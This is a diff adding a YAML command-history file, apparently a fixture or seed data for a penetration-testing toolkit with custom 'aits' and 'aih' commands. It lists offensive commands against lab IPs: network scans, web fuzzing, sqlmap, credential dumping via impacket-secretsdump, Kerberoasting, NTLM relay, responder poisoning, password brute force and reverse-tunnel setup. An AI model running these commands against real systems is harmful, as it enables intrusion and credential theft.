@@ -1,0 +1,76 @@
+- cmd: /oracle status
+  when: 1700000001
+- cmd: /oracle on
+  when: 1700000002
+- cmd: /oracle off
+  when: 1700000003
+- cmd: aits-oracle evaluate --json "nmap -sT -T2 -p 22,80,443 10.10.20.14"
+  when: 1700000004
+- cmd: aits-net status
+  when: 1700000005
+- cmd: aits-net traffic
+  when: 1700000006
+- cmd: aits-net listeners
+  when: 1700000007
+- cmd: aits-net capture eth0
+  when: 1700000008
+- cmd: aits-trace query --limit 20
+  when: 1700000009
+- cmd: aits-trace verify
+  when: 1700000010
+- cmd: aits-trace-toggle
+  when: 1700000011
+- cmd: aih ls creds
+  when: 1700000012
+- cmd: aih ls hosts
+  when: 1700000013
+- cmd: aih set
+  when: 1700000014
+- cmd: nmap -sS -T2 -p 22,80,443,445 10.10.20.14
+  when: 1700000015
+- cmd: nmap -sV -sC -oA /workspace/scans/initial 10.10.20.14
+  when: 1700000016
+- cmd: masscan 10.10.20.0/24 -p80,443,445 --rate 200
+  when: 1700000017
+- cmd: ffuf -u https://target/FUZZ -w /usr/share/seclists/Discovery/Web-Content/common.txt -mc 200,301,302,403
+  when: 1700000018
+- cmd: feroxbuster -u https://target -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -t 20
+  when: 1700000019
+- cmd: gobuster dir -u https://target -w /usr/share/seclists/Discovery/Web-Content/common.txt
+  when: 1700000020
+- cmd: nuclei -u https://target -severity high,critical -rl 20
+  when: 1700000021
+- cmd: sqlmap -u "https://target/item?id=1" --batch --level=1 --risk=1
+  when: 1700000022
+- cmd: httpx -u https://target -title -status-code -tech-detect
+  when: 1700000023
+- cmd: katana -u https://target -d 3
+  when: 1700000024
+- cmd: dalfox url "https://target/search?q=test"
+  when: 1700000025
+- cmd: netexec smb 10.10.20.0/24 --shares
+  when: 1700000026
+- cmd: nxc smb 10.10.20.10 -u user -p pass --shares
+  when: 1700000027
+- cmd: impacket-secretsdump domain/user:pass@10.10.20.10
+  when: 1700000028
+- cmd: impacket-GetUserSPNs domain/user:pass -dc-ip 10.10.20.10 -request
+  when: 1700000029
+- cmd: impacket-ntlmrelayx -tf targets.txt -smb2support
+  when: 1700000030
+- cmd: certipy find -u user@domain.local -p pass -dc-ip 10.10.20.10 -vulnerable
+  when: 1700000031
+- cmd: bloodhound-python -d domain.local -u user -p pass -ns 10.10.20.10 -c DCOnly
+  when: 1700000032
+- cmd: evil-winrm -i 10.10.20.14 -u user -p pass
+  when: 1700000033
+- cmd: responder -I eth0 -A
+  when: 1700000034
+- cmd: coercer scan -t 10.10.20.10 -u user -p pass -d domain.local
+  when: 1700000035
+- cmd: chisel server -p 8000 --reverse
+  when: 1700000036
+- cmd: ligolo-proxy -selfcert -laddr 0.0.0.0:11601
+  when: 1700000037
+- cmd: hydra -L users.txt -P passwords.txt ssh://10.10.20.14
+  when: 1700000038
